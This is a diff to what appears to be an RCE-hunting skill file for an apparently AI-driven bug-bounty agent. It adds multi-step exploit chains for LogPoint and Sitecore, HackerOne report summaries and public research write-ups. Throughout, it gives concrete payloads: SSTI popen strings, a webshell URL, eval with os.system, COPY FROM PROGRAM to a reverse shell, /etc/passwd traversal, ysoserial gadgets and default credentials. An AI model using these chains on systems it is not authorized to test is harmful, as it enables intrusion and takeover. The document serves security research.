+- **Real shape:** CVE-2025-53770 / 53771 ToolShell (emergency advisory); SP2013 unpatched-by-EoL exposure. Cross-refs `hunt-sharepoint` ToolShell precondition chain and `hunt-aspnet` ViewState dual-parser anti-pattern.
 
 ### Chain 6 — XXE + PHP `expect://` Stream Wrapper → Direct RCE on Legacy PHP
 
@@ -1577,6 +1777,26 @@ RCE in 2020-2026 rarely arrives at a single sink. Every modern RCE is composed o
 - **C.** Trigger the path that evaluates the config/command (log line, `/render/*` request, scan, mail send).
 - **Real shape:** Grafana CRLF config stanza (H1); ownCloud files_antivirus path→PHP interpreter (H1 #903872); GHES syslog-ng program() destination.
 
+### Chain 9 — Exposed Internal Route → Forged S2S Token → SSRF-to-Localhost Secret → Session Mint → Trusted Import → eval RCE (LogPoint 6-bug shape)
+
+- **A.** Map the edge proxy's `location` rewrites; prepend its public prefix to guessed internal paths to reach service routes never meant to be public (validate-cookie, SSO, API dispatcher).
+- **B.** Recover a hard-coded service-to-service JWT secret from bytecode/JARs/client bundles → forge `token_type=AUTH` + admin-role tokens for every endpoint in the microservice plane; replay the returned API key on its near-twin endpoint to discover the bundled hidden internal superuser.
+- **C.** SSRF through a config "test"/preview fetcher whose URL is built by string concatenation with no allowlist (append a query string early so appended fragments become query) → hit a host-only endpoint that returns an admin secret.
+- **D.** Mint a real session with the secret (`user`+`secret`+`CSRFToken=undefined` POST) on the legacy backend that the S2S tokens never reached.
+- **E.** Find an eval/exec sink behind a UI-only type validator (rule engine `eval(str(left)+op+str(right))`, operator whitelisted, operands raw); bypass validation via export→decrypt(static key)→modify→re-encrypt→import.
+- **F.** Attach the rule to an always-matching search; fire the threshold → eval fires → RCE.
+- **Impact:** pre-auth (or low-auth) full compromise of a security appliance; each individual bug ceiling was "Informational/Low" — the chain is Critical.
+- **Real shape:** Mehmet Ince / LogPoint — 6 bugs + 1 export feature; CVE-2024-48950 (auth/CSRF bypass), CVE-2024-48951 (SSRF), CVE-2024-48952 (static JWT secret). Cross-refs `hunt-authorization` (steps A–B), `hunt-ssrf` (URL-concat + query-string swallow).
+
+### Chain 10 — Pre-Auth HTML Cache Poisoning → Stored XSS on Cached Pages → Admin Session → Post-Auth Deserialization RCE (Sitecore XP shape)
+
+- **A.** Find a reflection-callable cache-write method on a pre-auth handler (Sitecore: `XamlPageHandlerFactory` `GET /-/xaml/...` → `AjaxScriptManager.Dispatch` → `DispatchXmlControl` reflection invoke limited to methods whose full name contains `Sitecore.`; `XmlControl` subclasses extend `Sitecore.Web.UI.WebControl` and pass the whitelist) → invoke `AddToCache(cacheKey, html)` to overwrite any HTML cache entry (CVE-2025-53693).
+- **B.** Recover cache keys: brute-force likely compositions (item path + `_#lang:` + VaryBy flags + `_#index`) or enumerate precisely if the ItemService API is internet-exposed/anonymous (`/sitecore/api/ssc/item` — 404 = exposed; search reveals `Cacheable`/`VaryBy*`; restricted-user TotalCount-vs-empty-Results oracle brute-forces GUIDs via Solr wildcards, CVE-2025-53694).
+- **C.** Poison a cached page with attacker JavaScript → any privileged user who views it leaks session/CSRF (stored XSS at scale, pre-auth).
+- **D.** With admin/Content-Editor session: drive attacker HTML through `convertToRuntimeHtml` → `ConvertWebControls` iframe parser → `Sitecore.Convert.Base64ToObject` unrestricted BinaryFormatter on the `{id}_inner` value attr → ysoserial.net gadget → RCE (CVE-2025-53691). Trigger: Content Editor → Edit HTML → Fix, or the 3-request HTTP path (EditHtml.aspx `__PARAMETERS=edithtml:fix` → response `hdl` handler token → FixHtml.aspx?hdl=...); Content Editor rights suffice — write permission on items not required for the HTTP path.
+- **Impact:** fully-patched Sitecore XP (10.4.1 rev. 011628 at discovery) pre-auth → RCE; ~22,000 internet-facing instances.
+- **Real shape:** Piotr Bazydlo / watchTowr Labs (WT-2025-0023/0019/0027; CVE-2025-53693/53691/53694; part-1 companions CVE-2025-34509/34510/34511 — hardcoded creds, path-traversal RCE, SPE-extension RCE). Cross-refs `hunt-cache-poison` (reflection AddToCache + key enumeration), `hunt-deserialization` (Base64ToObject), `hunt-xss` (stored-XSS-to-session-theft).
+
 ### Operator-level pattern
 
 Every modern RCE chain has two halves: **the bytes get there** (SSRF, SQLi, upload, prototype-pollution, ViewState, XXE, cache-write, config-CRLF) and **the bytes get interpreted** (lambda invoke, COPY PROGRAM, webshell handler, child_process.spawn, deserializer gadget, expect://, config exec stanza). Hunt for the first half; the second is usually one of the patterns above. If your first-half primitive doesn't compose with any of these — pause before submitting. "Could lead to RCE" is Low/Medium; "RCE demonstrated end-to-end" is Critical.
@@ -1593,7 +1813,7 @@ Cross-references:
 
 ## Disclosed Report Citations
 
-Distilled methodology from 209 public HackerOne RCE disclosures. `H1 #ID` references the report; the text captures the transferable technique (subclass, payload, root cause, lesson). Duplicates and memory-corruption-only writeups are omitted. Two reports in the source set (H1 #2871792, #3340109) appear AI-fabricated (no reproducible technique) and are excluded.
+Distilled methodology from 210 public HackerOne RCE disclosures. `H1 #ID` references the report; the text captures the transferable technique (subclass, payload, root cause, lesson). Duplicates and memory-corruption-only writeups are omitted. Two reports in the source set (H1 #2871792, #3340109) appear AI-fabricated (no reproducible technique) and are excluded.
 
 To read a raw body for a cited ID, run `scripts/tools/fetch-h1-report.py <id>`; if it reports "not disclosed / not found", proceed with the distilled teaching above. NEVER fabricate report content.
 
@@ -1674,6 +1894,7 @@ To read a raw body for a cited ID, run `scripts/tools/fetch-h1-report.py <id>`; 
 - **H1 #696198** — WordPress articulate plugin zip-upload → webshell in `wp-content/uploads/articulate_uploads/`.
 - **H1 #678727** — Nextcloud datadirectory inside webroot → uploaded `.php` directly served/executed.
 - **H1 #683965** — Sonatype Nexus `overrideLocalStorageUrl` → write `calc.exe` to Windows Startup → SYSTEM RCE.
+- **H1 #3712279** — Burp Suite browser-powered crawl: page-controlled `<input type="file">` `accept` metadata resolved with path traversal → attacker `.bat` written to the Windows Startup folder → delayed code execution — High.
 - **H1 #841947** — Concrete5 log path → `.php` webshell via parameter omission (drop the `.log`-check field).
 - **H1 #982130** — Concrete5 update-channel MITM (HTTP manifest + `direct_download_url`) → zip into webroot.
 - **H1 #1102067** — Concrete5 design-dialog `bFilename` LFI → PHP include of attacker PNG.
@@ -1738,6 +1959,15 @@ To read a raw body for a cited ID, run `scripts/tools/fetch-h1-report.py <id>`; 
 - **H1 #820146** — PHPUnit `eval-stdin.php` shipped in webroot → `php://stdin` RCE.
 - **H1 #809012** — Node eval-sandbox (notevil) escape via `Object.getOwnPropertyDescriptors(fn.__proto__).constructor` → `process.mainModule.constructor._load`.
 
+### Public research (non-H1)
+- **New Method to Leverage Unsafe Reflection and Deserialisation to RCE on Rails** — Alex Brown, elttam (elttam.com/blog/rails-sqlite-gadget-rce). Reflection half: `params[:type].constantize.new(*args)` (also `safe_constantize`/`const_get`) → instantiate `SQLite3::Database` with `extensions: ['/proc/self/fd/N']` (sqlite3 `v2.4.0+`; gem default on minimal Rails; historic `Logger`/`Kernel#open` `|cmd` gadget dead since 2017). Marshal half: `DeprecatedInstanceVariableProxy` (CVE-2013-0156 lineage, Hailey Somerville; `@deprecator` ivar now required) → `SQLite3Adapter#connect!` → `SQLite3::Database.new(..., extensions:)` — same native `.so` load, needs sqlite3 + activerecord + activesupport (all default). Constructor survey via semgrep (1000+ sinks): `RDoc::RI::Driver`, `Logger`, `Gem::ConfigFile`, `TCPSocket`/`TCPServer` port oracle, `SQLite3Adapter` folder-create, `ActiveSupport::ConfigurationFile` file read, `ENV` leak. Write half (Rack tempfile + fd symlink) owned by `hunt-file-upload`. Detection: brakeman `check_unsafe_reflection`.
+
+- **Inside PostHog: How SSRF, a ClickHouse SQL Escaping 0day, and Default PostgreSQL Credentials Formed an RCE Chain** — Mehmet Ince (@mdisec), mehmetince.net (mehmetince.net/inside-posthog-how-ssrf-a-clickhouse-sql-escaping-0day-and-default-postgresql-credentials-formed-an-rce-chain-zdi-25-099-zdi-25-097-zdi-25-096). Four-bug composition: (1) webhook URL validation on the *test* endpoint only — PATCH save + Rust hook-worker fetch unchecked, worker follows redirects (POST→GET) onto internal ClickHouse HTTP API 8123; (2) `postgresql()` table-function wrong-dialect escaping — ClickHouse emits MySQL-style `\'`, PostgreSQL standard_conforming_strings treats backslash as literal → dangling-quote SQLi (ZDI-25-099); (3) `;END;` closes the GET read-only transaction, dollar-quoting `$$` smuggles `COPY cmd_exec FROM PROGRAM` past the escaper; (4) static docker-internal names + default Postgres creds (`db:5432`, posthog/posthog) → reverse shell as postgres. Companion fixes ZDI-25-097/ZDI-25-096; CVEs CVE-2024-9710, CVE-2025-1522, CVE-2025-1521; SSRF lineage CVE-2023-46746 (GHSL-2023-185 / GHSA-wqqw-r8c5-j67c). Lessons: validate at *use* time, not *test* time; cross-engine query builders inherit the wrong dialect's escaping; dollar-quoting bypasses quote-escaping entirely. RCE half logged in Chain 2 amplifier.
+- **Cache Me If You Can: Sitecore Experience Platform Cache Poisoning to RCE** — Piotr Bazydlo, watchTowr Labs (labs.watchtowr.com/cache-me-if-you-can-sitecore-experience-platform-cache-poisoning-to-rce). Full chain in Chain 10. WT-2025-0023/CVE-2025-53693: pre-auth reflection `AddToCache` HTML cache poisoning via Xaml AjaxScriptManager (`Sitecore.*`-only method whitelist, `XmlControl` → `Sitecore.Web.UI.WebControl` subclass passes). WT-2025-0027/CVE-2025-53694: ItemService API info disclosure + restricted-user TotalCount-vs-empty-Results oracle → Solr-wildcard GUID brute-force of cache keys. WT-2025-0019/CVE-2025-53691: post-auth `Convert.Base64ToObject` unrestricted BinaryFormatter via `convertToRuntimeHtml` iframe parsing. Part-1 companions: WT-2025-0024/CVE-2025-34509 hardcoded credentials, WT-2025-0032/CVE-2025-34510 post-auth path-traversal RCE, WT-2025-0025/CVE-2025-34511 Sitecore PowerShell Extension RCE. Lessons: boring-looking reflection methods taking string args can be full cache-write primitives; route-removal "patches" leave deserialization sinks intact behind fewer doors; ItemService-style admin APIs exposed for "inter-instance" use are unauth enumerators.
+- **The Story of a Perfect Exploit Chain: Six Bugs That Looked Harmless Until They Became Pre-Auth RCE in a Security Appliance** — Mehmet Ince (@mdisec), mehmetince.net (mehmetince.net/the-story-of-a-perfect-exploit-chain-six-bugs-that-looked-harmless-until-they-became-pre-auth-rce-in-a-security-appliance). Full chain in hunt-rce Chain 9. RCE half: (4) config-test SSRF — scheme+host+port+path concatenated with zero validation, early `?q=` trick swallows appended fragments, response echoes request+response (read oracle), target `127.0.0.1:18000/private/user_access_key` returns admin `secret_key`, then `POST /initapp` (`user`, `secret`, `CSRFToken=undefined`) mints the admin session (CVE-2024-48951); (5) rule-engine `eval(str(left)+str(operator)+str(right))` with operator-only whitelist and an unused integer-casting getter; (6) Export/Import alert-rule PAK encrypted with static passphrase `ImmUnEsEcUrIty` → MD5 hex AES-CFB key, zero IV, 16-byte HMAC, `v2:` prefix (legacy ECB) — import skips the UI's integer validator, `condition_value=eval("__import__('os').system(...)")` wrapped to survive operand concat, triggered by an always-matching livesearch at threshold. Vendor CVEs: CVE-2024-48950/48951/48952, CVE-2024-48953 (unauth plugin registration), CVE-2024-56084/56085/56086/56087 (normalizer/template RCEs). Lessons: read import paths for trust-after-decrypt; `get_*` casters that exist but are never called are a smell; "test connection" fields are URL-concat SSRF.
+
+- **Write Path Traversal to a RCE Art Department** — Diyan Apostolov, Critical Thinking - Bug Bounty Podcast (lab.ctbb.show/research/write-path-traversal-to-RCE-art-department). Multi-language continuation of his ASP.NET MVC View Engine search-pattern research (owned by hunt-aspnet Phase 8). Rails: wildcard `*action` + Zeitwerk + implicit render = CVE-2014-0130 — file disclosure (`GET /pages/../../../../etc/passwd`, `config/database.yml`), write-ERB-anywhere → trigger via URL traversal through the wildcard, autoloaded malicious controller (`skip_before_action :verify_authenticity_token` + backtick `render plain:`), `get '/:controller/:action/:id'` wildcard-controller variant with `%2F`. Black-box detection: `ActionView::MissingTemplate: Missing template pages/../../../../etc/passwd` echo = wildcard + traversal-accepted + implicit-render all confirmed (vs `No route matches` = explicit routing only); golden test `grep -i "missing template\|passwd"`; random-action 200/500-vs-404 diff; timing varies by path depth; probe `/render/ /pages/ /docs/ /help/ /content/ /api/ /admin/`. No-wildcard ≠ zero: exact-path template overwrite / modify-existing-template still RCE. Cross-framework matrix: Express `settings[view options][outputFunctionName]` options injection needs NO file write (CVE-2022-29078 EJS, CVE-2022-25967 Eta), Laravel `view($name)` path traversal, Django/Flask dynamic template names + `{app}/__init__.py` overwrite, Go sandbox (file read only). Attacker pitfalls ranked: wrong extension, wrong target path (static dirs don't execute), auto-reload semantics. Source reference list: CVE-2014-0130, CVE-2022-29078, CVE-2022-25967, OWASP Testing Guide v4 template injection, PortSwigger SSTI.
+
 ---
 
 ## Validation Subagent
@@ -1754,8 +1984,9 @@ This gate prevents false positives, hallucinated impact, and non-reproducible fi
 ## Related Skills & Chains
 
 - **`hunt-ssti`** — Template engines that hit `eval()`/`exec()`/`os.system()` are RCE hiding behind a render call. Chain primitive: Jinja2 `{{config.__class__.__init__.__globals__['os'].popen('id').read()}}` reflected in email-template preview → unauthenticated RCE as the worker process. Smarty `{php}`, Liquid Drop introspection, Velocity, and Twig all route here.
-- **`hunt-file-upload`** — File-write primitives become RCE when the upload directory is web-served, processed by a deserializer, or loaded by a `.htaccess`/`web.config`. Chain primitive: SVG/PHP polyglot bypasses MIME check → direct `GET /uploads/shell.php?cmd=id` → RCE; or DOCX with `phar://` stream wrapper → PHP object deserialization → RCE. Also zip-slip on every archive extractor.
-- **`hunt-ssrf`** — When the RCE primitive lives on an internal-only endpoint (admin console, internal Redis, Jenkins script-console, Flink/Jolokia/Kafka on localhost), gate it through an SSRF. Chain primitive: external SSRF → `http://127.0.0.1:8080/manage/scriptText` (Jenkins/Tomcat) → Groovy `Runtime.exec` → RCE; or SSRF → `gopher://redis:6379` write to crontab → RCE; or jsreport SSRF → `execModulePath` require.
+- **`hunt-file-upload`** — File-write primitives become RCE when the upload directory is web-served, processed by a deserializer, or loaded by a `.htaccess`/`web.config`. Chain primitive: SVG/PHP polyglot bypasses MIME check → direct `GET /uploads/shell.php?cmd=id` → RCE; or DOCX with `phar://` stream wrapper → PHP object deserialization → RCE. Also zip-slip on every archive extractor. Rack multipart tempfiles (`/tmp/RackMultipart*` written even on 404 routes) plus the `/proc/self/fd` symlink are the write half of the constantize→SQLite3-extension chain. Filename-metadata traversal writes (client/page-controlled filename → pre-existing parent dirs, H1 #3712279) hand this skill the autostart half: `hunt-file-upload` confirms the escaped write, this skill owns the persistence target and trigger.
+- **`hunt-ssrf`** — When the RCE primitive lives on an internal-only endpoint (admin console, internal Redis, Jenkins script-console, Flink/Jolokia/Kafka on localhost), gate it through an SSRF. Chain primitive: external SSRF → `http://127.0.0.1:8080/manage/scriptText` (Jenkins/Tomcat) → Groovy `Runtime.exec` → RCE; or SSRF → `gopher://redis:6379` write to crontab → RCE; or jsreport SSRF → `execModulePath` require. Config-test/preview fetchers that concatenate scheme+host+port+path are this shape — append `?q=` early so the runner's appended path/port fragments become query; host-only `/private/*` secret endpoints then mint sessions (LogPoint Chain 9).
+- **`hunt-authorization`** — Chains that begin with proxy-prefix internal exposure, forged service-to-service JWT tokens, or a hidden bundled superuser account (LogPoint steps A–B) hand this skill the authenticated surface where the eval/import sink lives.
 - **`hunt-aspnet`** — ASP.NET ViewState deserialization is a giant RCE class behind a known `__VIEWSTATE` parameter. Chain primitive: machineKey recovery (or leaked `<machineKey>` from `web.config` disclosure) → `ysoserial.net -p ViewState -g TypeConfuseDelegate` → RCE as `IIS APPPOOL\<name>`. Telerik and DNN deserialization live here too.
 - **`hunt-graphql`** — GraphQL mutation resolvers that write to cache/ML stores (Kibana SIEM `__proto__.sourceURL` prototype-pollution gadget) or that accept `entry-class`/`programArg`-style class parameters are RCE sinks.
 - **`hunt-jwt-confusion`** — Leaked signing secrets (JWT, Rails `secret_key_base`, Telerik RAU keys) are forge primitives that turn signed-cookie/session reads into Marshal/gadget RCE.
